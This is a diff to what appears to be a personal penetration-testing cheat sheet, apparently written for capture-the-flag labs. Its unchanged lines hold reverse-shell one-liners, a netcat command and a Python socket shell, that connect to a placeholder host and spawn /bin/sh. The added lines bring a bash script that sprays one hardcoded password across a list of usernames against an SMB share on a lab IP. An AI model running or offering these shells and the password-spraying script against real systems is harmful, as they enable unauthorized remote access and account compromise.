@@ -386,6 +386,33 @@ nc -e /bin/sh {host_IP} {port}
 python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("{host_IP}",{port}));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
 
 ```
+---
+Cool customizable bruteforce script
+```
+#!/bin/bash
+
+# Define variables
+password='Cicada$M6Corpb*@Lp#nZp!8'
+domain_or_ip="10.10.11.35"
+share="HR"   # replace with the SMB share you want to access
+
+# Loop through the file with usernames
+while IFS= read -r username; do
+    echo "Trying username: $username with password: $password"
+    
+    # Attempt to connect using smbclient
+    smbclient //$domain_or_ip/$share -U $username%$password -c exit
+
+    # Check the exit status to determine if the login was successful
+    if [ $? -eq 0 ]; then
+        echo "Login successful for user: $username"
+    else
+        echo "Login failed for user: $username"
+    fi
+done < userz.txt
+```
+
+---
 
 Good sources:
 
